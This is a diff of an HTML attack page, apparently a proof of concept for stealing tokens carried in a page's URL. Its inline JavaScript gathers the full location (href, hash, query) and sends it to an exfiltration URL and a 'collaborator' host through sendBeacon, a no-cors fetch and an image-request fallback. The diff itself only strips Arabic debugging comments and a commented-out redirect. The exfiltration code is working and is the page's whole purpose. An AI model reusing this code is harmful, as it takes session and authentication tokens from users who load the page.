@@ -19,7 +19,7 @@
         log('Hash: ' + window.location.hash);
         log('Search: ' + window.location.search);
 
-        // ابعت كل حاجة في الـ URL مش بس token
+        
         var fullData = {
             href: window.location.href,
             hash: window.location.hash,
@@ -38,20 +38,18 @@
             log('sendBeacon: sent');
         }
 
-        // 2. fetch مع no-cors
+        
         fetch(exfilUrl, { mode: 'no-cors' })
             .then(function() { log('fetch: success'); })
             .catch(function(e) { log('fetch error: ' + e); });
 
-        // 3. Image كـ fallback
+        
         var img = new Image();
         img.onload = function() { log('image: loaded'); };
         img.onerror = function() { log('image: error (لكن الطلب اتبعت)'); };
         img.src = COLLABORATOR + '/img?data=' + payload;
 
-        // متعملش redirect لو عايز تشوف الـ debug
-        // فك التعليق ده لما تتأكد إنه شغال
-        // setTimeout(function() { window.location.replace('https://example.com'); }, 3000);
+
     </script>
 </body>
 </html>
